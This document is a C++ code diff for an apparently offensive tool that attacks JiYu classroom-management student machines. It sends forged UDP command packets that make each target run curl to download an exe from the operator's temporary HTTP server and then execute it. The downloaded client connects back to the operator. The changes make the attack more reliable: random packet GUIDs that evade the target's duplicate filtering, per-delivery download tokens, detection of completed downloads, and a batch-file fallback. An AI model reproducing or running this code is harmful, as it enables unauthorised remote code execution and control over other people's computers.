@@ -25,6 +25,10 @@
 //
 
 #include "cim2_app.h"
+#include <chrono>
+#include <condition_variable>
+#include <map>
+#include <set>
 
 // 入侵主机（极域 COMD 0x0F + 临时 HTTP）
 // ---------------------------------------------------------------------------
@@ -37,14 +41,71 @@ static std::atomic<bool> g_deployBusy{false};
 // 投递用 HTTP 服务（常驻）
 //  - 程序启动即监听，从 8000 起逐个尝试可用端口（8000..8099），全部被占才退回系统随机端口；
 //  - 服务在程序运行期间一直开着，多次投递 / 多台学生机同时下载互不影响；
-//  - 每个连接单独线程处理，完整读取请求头后再回文件，支持 GET / HEAD。
+//  - 每个连接单独线程处理，完整读取请求头后再回文件，支持 GET / HEAD；
+//  - 只服务本次投递登记过的文件名 token（/c?n=c<8位hex>.exe），其余一律 404。
 // ---------------------------------------------------------------------------
 static std::mutex g_httpMu;
 static std::string g_httpFile;                 // 已写入回连配置的客户端 exe
+static std::mutex g_prepMu;                    // 串行化 PrepareDeployFile / ResetDeployFile
 std::atomic<uint16_t> g_httpPort{0};
-static std::atomic<int> g_httpHits{0};         // 成功响应次数（用于判断学生机是否来取）
 std::atomic<bool> g_httpRunning{false};
 static std::atomic<bool> g_deployFileReady{false};
+
+// 本次投递的待下载文件登记：文件名 token -> 目标 IP
+struct Cim2Pending {
+    std::string target;
+    ULONGLONG stamp = 0;
+};
+static std::mutex g_pendingMu;
+static std::map<std::string, Cim2Pending> g_pendingDl;
+static const ULONGLONG kPendingTtlMs = 10 * 60 * 1000;
+static void PrunePendingLocked(ULONGLONG now) {
+    for (auto it = g_pendingDl.begin(); it != g_pendingDl.end();) {
+        if (now - it->second.stamp > kPendingTtlMs) it = g_pendingDl.erase(it);
+        else ++it;
+    }
+}
+static bool RegisterPending(const std::string& name, const std::string& target) {
+    std::lock_guard<std::mutex> lk(g_pendingMu);
+    ULONGLONG now = GetTickCount64();
+    PrunePendingLocked(now);
+    if (g_pendingDl.count(name)) return false;
+    g_pendingDl[name] = Cim2Pending{ target, now };
+    return true;
+}
+static bool LookupPending(const std::string& name, std::string& target) {
+    std::lock_guard<std::mutex> lk(g_pendingMu);
+    PrunePendingLocked(GetTickCount64());
+    auto it = g_pendingDl.find(name);
+    if (it == g_pendingDl.end()) return false;
+    target = it->second.target;
+    return true;
+}
+static void ErasePending(const std::string& name) {
+    std::lock_guard<std::mutex> lk(g_pendingMu);
+    g_pendingDl.erase(name);
+}
+
+// 下载完成（服务端判定，按文件名 token 归属某一次投递）：
+// 响应体全部发出后 shutdown(SD_SEND)，等学生机 curl 收完文件并主动关闭连接（recv==0）。
+// 每个 token 只有对应的一次投递在等，不再用全局计数（任何 HTTP 访问都会误触发）。
+static std::mutex g_dlDoneMu;
+static std::condition_variable g_dlDoneCv;
+static std::set<std::string> g_dlDoneNames;
+static void MarkDownloadDone(const std::string& name) {
+    {
+        std::lock_guard<std::mutex> lk(g_dlDoneMu);
+        g_dlDoneNames.insert(name);
+    }
+    g_dlDoneCv.notify_all();
+}
+static bool WaitDownloadDone(const std::string& name, int timeoutMs) {
+    std::unique_lock<std::mutex> lk(g_dlDoneMu);
+    bool ok = g_dlDoneCv.wait_for(lk, std::chrono::milliseconds(timeoutMs),
+                                  [&] { return g_dlDoneNames.count(name) > 0; });
+    if (ok) g_dlDoneNames.erase(name);
+    return ok;
+}
 
 static void DeployStatus(const std::string& s) {
     {
@@ -64,8 +125,38 @@ static bool HttpSendAll(SOCKET s, const std::string& data) {
     return true;
 }
 
-static void HandleHttpClient(SOCKET c) {
-    // 收完请求头（最多少量几次 recv），不读正文
+static int HexVal(char c) {
+    if (c >= '0' && c <= '9') return c - '0';
+    if (c >= 'a' && c <= 'f') return c - 'a' + 10;
+    if (c >= 'A' && c <= 'F') return c - 'A' + 10;
+    return -1;
+}
+
+// 请求行：GET /c?n=c<8位十六进制>.exe HTTP/1.1 —— 只认本次投递登记的 token
+static std::string ParseDownloadToken(const std::string& req) {
+    size_t sp = req.find(' ');
+    if (sp == std::string::npos) return std::string();
+    size_t e = req.find(' ', sp + 1);
+    if (e == std::string::npos) e = req.size();
+    std::string target = req.substr(sp + 1, e - sp - 1);
+    if (target.compare(0, 3, "/c?") != 0) return std::string();
+    std::string query = target.substr(3);
+    if (query.compare(0, 2, "n=") != 0) return std::string();
+    std::string name = query.substr(2);
+    size_t amp = name.find('&');
+    if (amp != std::string::npos) name = name.substr(0, amp);
+    if (name.size() != 13 || name[0] != 'c' || name.compare(9, 4, ".exe") != 0)
+        return std::string();
+    for (size_t i = 1; i < 9; ++i)
+        if (HexVal(name[i]) < 0) return std::string();
+    return name;
+}
+
+static void HandleHttpClient(SOCKET c, const std::string& peerIp) {
+    // 读请求头超时：只建连不发数据的连接不能永久占住处理线程
+    DWORD rto = 5000;
+    setsockopt(c, SOL_SOCKET, SO_RCVTIMEO, (const char*)&rto, sizeof(rto));
+
     std::string req;
     char buf[1024];
     for (int i = 0; i < 16 && req.find("\r\n\r\n") == std::string::npos; ++i) {
@@ -73,7 +164,17 @@ static void HandleHttpClient(SOCKET c) {
         if (n <= 0) break;
         req.append(buf, (size_t)n);
     }
-    bool headOnly = req.compare(0, 4, "HEAD") == 0;
+    bool headOnly = req.compare(0, 5, "HEAD ") == 0;
+    bool isGet = req.compare(0, 4, "GET ") == 0;
+
+    std::string token = (isGet || headOnly) ? ParseDownloadToken(req) : std::string();
+    std::string targetIp;
+    if (token.empty() || !LookupPending(token, targetIp)) {
+        HttpSendAll(c, "HTTP/1.1 404 Not Found\r\nContent-Length: 0\r\n"
+                       "Connection: close\r\n\r\n");
+        closesocket(c);
+        return;
+    }
 
     std::string data;
     {
@@ -96,12 +197,36 @@ static void HandleHttpClient(SOCKET c) {
                       "Content-Type: application/octet-stream\r\n"
                       "Content-Length: " + std::to_string(data.size()) + "\r\n"
                       "Connection: close\r\n\r\n";
-    if (HttpSendAll(c, hdr) && (headOnly || HttpSendAll(c, data)))
-        g_httpHits.fetch_add(1);
-    // 给对端一点时间收完再关，避免 RST 导致 curl 报 "transfer closed"
-    Sleep(50);
+    if (!HttpSendAll(c, hdr) || (headOnly || !HttpSendAll(c, data))) {
+        closesocket(c);
+        return;
+    }
+    if (headOnly) { shutdown(c, SD_SEND); closesocket(c); return; }
+
+    // 下载完成判定：响应全部发出后 shutdown(SD_SEND)，对端收完并关闭连接（recv 返回 0）
+    // 才算下载完成；RST/错误或 10 秒内不关闭都判定未完成（curl --retry 可重试，登记保留）。
     shutdown(c, SD_SEND);
+    bool complete = false;
+    ULONGLONG t0 = GetTickCount64();
+    while (GetTickCount64() - t0 < 10000) {
+        fd_set rd;
+        FD_ZERO(&rd);
+        FD_SET(c, &rd);
+        timeval tv{0, 100 * 1000};
+        int r = select(0, &rd, nullptr, nullptr, &tv);
+        if (r < 0) break;
+        if (r == 0) continue;
+        char tmp[64];
+        int n = recv(c, tmp, sizeof(tmp), 0);
+        if (n == 0) { complete = true; break; }
+        if (n < 0) break;
+    }
     closesocket(c);
+    if (complete) {
+        ErasePending(token);
+        MarkDownloadDone(token);
+    }
+    (void)peerIp;
 }
 
 void HttpServerThread() {
@@ -110,12 +235,16 @@ void HttpServerThread() {
     for (int port = 8000; port < 8100; ++port) {
         SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
         if (s == INVALID_SOCKET) break;
+#ifdef SO_EXCLUSIVEADDRUSE
+        BOOL excl = TRUE;
+        setsockopt(s, SOL_SOCKET, SO_EXCLUSIVEADDRUSE, (char*)&excl, sizeof(excl));
+#endif
         sockaddr_in a{};
         a.sin_family = AF_INET;
         a.sin_addr.s_addr = INADDR_ANY;
         a.sin_port = htons((u_short)port);
         if (bind(s, (sockaddr*)&a, sizeof(a)) == SOCKET_ERROR ||
-            listen(s, 16) == SOCKET_ERROR) {
+            listen(s, SOMAXCONN) == SOCKET_ERROR) {
             closesocket(s);
             continue;
         }
@@ -158,9 +287,13 @@ void HttpServerThread() {
         timeval tv{0, 300000};
         int r = select(0, &rd, nullptr, nullptr, &tv);
         if (r <= 0) continue;
-        SOCKET c = accept(ls, nullptr, nullptr);
+        sockaddr_in peer{};
+        socklen_t peerLen = sizeof(peer);
+        SOCKET c = accept(ls, (sockaddr*)&peer, &peerLen);
         if (c == INVALID_SOCKET) continue;
-        std::thread(HandleHttpClient, c).detach();
+        char ipBuf[64] = {0};
+        inet_ntop(AF_INET, &peer.sin_addr, ipBuf, sizeof(ipBuf));
+        std::thread(HandleHttpClient, c, std::string(ipBuf)).detach();
     }
     closesocket(ls);
     g_httpPort.store(0);
@@ -172,12 +305,12 @@ static void EnsureHttpServer() {
         std::thread(HttpServerThread).detach();
 }
 
-// 释放内嵌客户端并写入本机回连配置（IP:监听端口）。整个运行期只做一次，
-// 监听端口在启动参数确定后不再变化。
+// 释放内嵌客户端并写入本机回连配置（IP:监听端口）。
+// 写入与 HTTP 线程读文件都在 g_httpMu 下进行，切网卡重写时不会读到半截 exe。
 static bool ExtractResToFile(const wchar_t* name, const std::string& pathUtf8);
 static bool PatchClientConfig(const std::string& pathUtf8,
                               const std::string& ip, int port);
-bool PrepareDeployFile() {
+static bool PrepareDeployFileLocked() {
     if (g_deployFileReady.load()) return true;
     std::string local = GetLocalIPv4();
     if (local.empty()) return false;
@@ -185,17 +318,27 @@ bool PrepareDeployFile() {
     wchar_t tmp[MAX_PATH] = {0};
     GetTempPathW(MAX_PATH, tmp);
     std::string tmpExe = WideToUtf8(std::wstring(tmp) + L"CIM2Client.exe");
-    if (!ExtractResToFile(L"CIM2CLIENT", tmpExe)) return false;
-    if (!PatchClientConfig(tmpExe, local, g_port)) {
+
+    std::lock_guard<std::mutex> hlk(g_httpMu);
+    bool ok = ExtractResToFile(L"CIM2CLIENT", tmpExe) &&
+              PatchClientConfig(tmpExe, local, g_port);
+    if (!ok) {
         DeleteFileW(std::filesystem::u8path(tmpExe).c_str());
         return false;
     }
-    {
-        std::lock_guard<std::mutex> lk(g_httpMu);
-        g_httpFile = tmpExe;
-    }
+    g_httpFile = tmpExe;
     g_deployFileReady.store(true);
     return true;
+}
+bool PrepareDeployFile() {
+    std::lock_guard<std::mutex> plk(g_prepMu);
+    return PrepareDeployFileLocked();
+}
+// 设置里切换网卡后：按新 IP 重新写一份内嵌客户端的回连配置
+void ResetDeployFile() {
+    std::lock_guard<std::mutex> plk(g_prepMu);
+    g_deployFileReady.store(false);
+    PrepareDeployFileLocked();
 }
 
 static std::string FixedW(const std::string& utf8, size_t slot) {
@@ -205,6 +348,37 @@ static std::string FixedW(const std::string& utf8, size_t slot) {
     if (bytes > slot - 2) bytes = slot - 2;
     if (bytes) std::memcpy(&out[0], w.data(), bytes);
     return out;
+}
+
+// 生成每个 COMD 包都必须不同的 16 字节 GUID。
+// 根因备忘（2026-12-20 实测）：极域学生端按 GUID 去重——同一个 GUID 的 COMD 命令只执行
+// 一次，之后在 StudentMain 整个生命周期内静默丢弃。旧实现用 std::rand() 且从未 srand()，
+// 每次重启 CIM2Server 都得到完全相同的序列（首包恒为 2923be84 e16cd6ae 529049f1 f1bbe9eb），
+// 于是只要学生端之前见过该 GUID（上一次投递、旧版进程），重启服务端后再点「空降」就会
+// 被当成重复包丢掉：30 秒没有任何 HTTP 请求，而换随机 GUID 的包/重启学生端后立刻成功。
+static std::string FreshGuid16() {
+    std::string g(16, '\0');
+    typedef BOOLEAN(WINAPI* RtlGenRandomFn)(PVOID, ULONG);
+    static RtlGenRandomFn rnd = []() -> RtlGenRandomFn {
+        HMODULE m = LoadLibraryW(L"advapi32.dll");
+        return m ? (RtlGenRandomFn)GetProcAddress(m, "SystemFunction036") : nullptr;
+    }();
+    if (rnd && rnd(&g[0], 16)) return g;
+    // 兜底：时间戳 + 高精度计数器 + 进程/线程 ID + 原子序号混合，保证跨进程/重启也不重复
+    static std::atomic<uint64_t> seq{0};
+    LARGE_INTEGER qpc{};
+    QueryPerformanceCounter(&qpc);
+    uint64_t x = (uint64_t)GetTickCount64() * 0x9E3779B97F4A7C15ull ^
+                 (uint64_t)qpc.QuadPart ^ ((uint64_t)GetCurrentProcessId() << 32) ^
+                 ((uint64_t)GetCurrentThreadId() << 16) ^
+                 (++seq * 0xD1B54A32D192ED03ull);
+    for (int i = 0; i < 16; ++i) {
+        x ^= x >> 12;
+        x ^= x << 25;
+        x ^= x >> 27;
+        g[i] = (char)((x * 2685821657736338717ull) >> 56);
+    }
+    return g;
 }
 
 static std::string BuildComd(uint32_t cat, uint32_t cmd, const std::string& params) {
@@ -220,9 +394,10 @@ static std::string BuildComd(uint32_t cat, uint32_t cmd, const std::string& para
     PutU32(pkt, 0x434F4D44u);       // "DMOC"
     PutU32(pkt, 0x00010000u);
     PutU32(pkt, 28 + 16 + n - 28);
-    for (int i = 0; i < 16; ++i) pkt.push_back((char)(std::rand() & 0xFF));
+    pkt += FreshGuid16();
     PutU32(pkt, 0x80000010u);
-    PutU32(pkt, (uint32_t)std::rand());
+    static std::atomic<uint32_t> txnSeq{(uint32_t)GetTickCount()};
+    PutU32(pkt, (uint32_t)(txnSeq.fetch_add(1) * 2654435761u));
     PutU32(pkt, n);
     PutU32(pkt, 0);
     pkt += payload;
@@ -308,6 +483,16 @@ static bool PatchClientConfig(const std::string& pathUtf8,
     return f.good();
 }
 
+// 生成本次投递唯一的远程文件名：c<8位十六进制>.exe（同时是 HTTP 下载 token）
+static std::string MakeClientName() {
+    static std::atomic<unsigned> seq{0};
+    unsigned v = (unsigned)(((GetTickCount64() >> 4) ^ ((ULONGLONG)GetCurrentProcessId() << 8) ^
+                             ((ULONGLONG)++seq * 0x9E3779B9u)) & 0xFFFFFFFFu);
+    char buf[24];
+    std::snprintf(buf, sizeof(buf), "c%08x.exe", v);
+    return std::string(buf);
+}
+
 static void DeployThreadProc(int studentNo, int comdPort) {
     g_deployBusy.store(true);
     DeployStatus("正在准备内嵌客户端...");
@@ -350,14 +535,30 @@ static void DeployThreadProc(int studentNo, int comdPort) {
         return;
     }
 
-    std::string url = "http://" + local + ":" + std::to_string(hp) + "/c";
-    // 极域执行过长的命令行时可能崩溃：路径和文件名都尽量短
-    char tag[8] = {0};
-    std::snprintf(tag, sizeof(tag), "%02x", (unsigned)(GetTickCount64() & 0xFF));
-    std::string remotePath = std::string("C:\\Users\\Public\\c") + tag + ".exe";
-    std::string batPath = std::string("C:\\Users\\Public\\c") + tag + ".bat";
+    // 清掉上一轮遗留的登记/完成记录，生成本轮唯一 token 并登记目标
+    {
+        std::lock_guard<std::mutex> lk(g_pendingMu);
+        g_pendingDl.clear();
+    }
+    {
+        std::lock_guard<std::mutex> lk(g_dlDoneMu);
+        g_dlDoneNames.clear();
+    }
+    std::string name;
+    for (int i = 0; i < 32; ++i) {
+        name = MakeClientName();
+        if (RegisterPending(name, target)) break;
+        name.clear();
+    }
+    if (name.empty()) {
+        DeployStatus("失败：无法分配唯一的客户端文件名");
+        g_deployBusy.store(false);
+        return;
+    }
 
-    int hitsBefore = g_httpHits.load();
+    std::string url = "http://" + local + ":" + std::to_string(hp) + "/c?n=" + name;
+    std::string remotePath = "C:\\Users\\Public\\" + name;
+    std::string batPath = "C:\\Users\\Public\\" + name.substr(0, name.size() - 4) + ".bat";
 
     if (g_deployBat) {
         // bat 分批：三条很短的 echo 写入 bat，再执行。
@@ -374,56 +575,35 @@ static void DeployThreadProc(int studentNo, int comdPort) {
         Sleep(300);
         SendUdpRaw(target, comdPort,
                    BuildComdRun("cmd.exe",
-                                "/c echo start \"\" " + remotePath + ">>" + batPath));
+                                "/c echo start \"\" " + remotePath + " /restart>>" + batPath));
         Sleep(300);
         SendUdpRaw(target, comdPort, BuildComdRun("cmd.exe", "/c \"" + batPath + "\""));
     } else {
         // 直连：单条 curl 下载（默认方式，与实测可用的初代一致）。
-        // --retry 2 让 curl 自己应对瞬时网络波动；COMD 走 UDP 会丢包，
-        // 下载命令重复执行是安全的（覆盖写同一文件），连发 3 次提高到达率。
+        // 只发一次：UDP 命令要么到达执行、要么没通，不做重复连发。
+        // --retry 2 由 curl 自己应对瞬时网络波动。
         DeployStatus("HTTP " + std::to_string(hp) + " 已就绪，正在下发下载指令：" + url);
         std::string args = "-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
                            remotePath + "\" \"" + url + "\"";
         std::string dlPkt = BuildComdRun("curl.exe", args);
         SendUdpRaw(target, comdPort, dlPkt);
-        Sleep(120);
-        SendUdpRaw(target, comdPort, dlPkt);   // UDP 冗余重发 1
-        Sleep(120);
-        SendUdpRaw(target, comdPort, dlPkt);   // UDP 冗余重发 2
     }
 
-    // 等待学生机来取文件；HTTP 服务常驻，允许网络波动下重试。
-    bool got = false;
-    int resends = 0;
-    for (int i = 0; i < 600; ++i) {
-        if (g_httpHits.load() > hitsBefore) { got = true; break; }
-        // 6 秒 / 15 秒各补发一轮下载指令（UDP 丢包兜底）
-        if (!g_deployBat && ((i == 120) || (i == 300))) {
-            DeployStatus("尚未收到下载请求，补发第 " + std::to_string(++resends) + " 轮下载指令...");
-            std::string args = "-s -S -L --retry 2 --retry-delay 1 --create-dirs -o \"" +
-                               remotePath + "\" \"" + url + "\"";
-            SendUdpRaw(target, comdPort, BuildComdRun("curl.exe", args));
-        }
-        Sleep(50);
-    }
-
+    // 只等本次 token 的完成事件（HTTP 响应全部发出且对端 curl 收完关闭连接），最多 30 秒。
+    bool got = WaitDownloadDone(name, 30000);
     if (!got) {
-        DeployStatus("失败：目标 30 秒内没有来取文件。请检查：学生机极域是否在线 / "
+        ErasePending(name);
+        DeployStatus("失败：目标 30 秒内没有下载完成（未收到该次投递的完整 HTTP 请求）。请检查：学生机极域是否在线 / "
                      "COMD 端口是否为 " + std::to_string(comdPort) +
                      " / Windows 防火墙是否已允许本程序（专用+公用网络）");
         g_deployBusy.store(false);
         return;
     }
-    DeployStatus("文件已下发（HTTP 命中 " + std::to_string(g_httpHits.load()) +
-                 " 次），正在启动客户端...");
-    Sleep(1200);  // 等 curl 写完文件落盘
+    DeployStatus("客户端文件已完整送达（目标 " + target + "），正在启动客户端...");
     if (!g_deployBat) {
-        // 运行命令连发 3 次对抗 UDP 丢包。客户端有单实例保护，重复运行不会多开。
-        std::string runPkt = BuildComdRun(remotePath, "");
-        for (int k = 0; k < 3; ++k) {
-            SendUdpRaw(target, comdPort, runPkt);
-            Sleep(150);
-        }
+        // 运行命令只发一次；统一带 /restart：旧实例会被优雅关闭后由新实例接管。
+        std::string runPkt = BuildComdRun(remotePath, "/restart");
+        SendUdpRaw(target, comdPort, runPkt);
     }
     DeployStatus("完成。客户端启动后会自动连回 " + local + ":" + std::to_string(g_port));
     g_deployBusy.store(false);
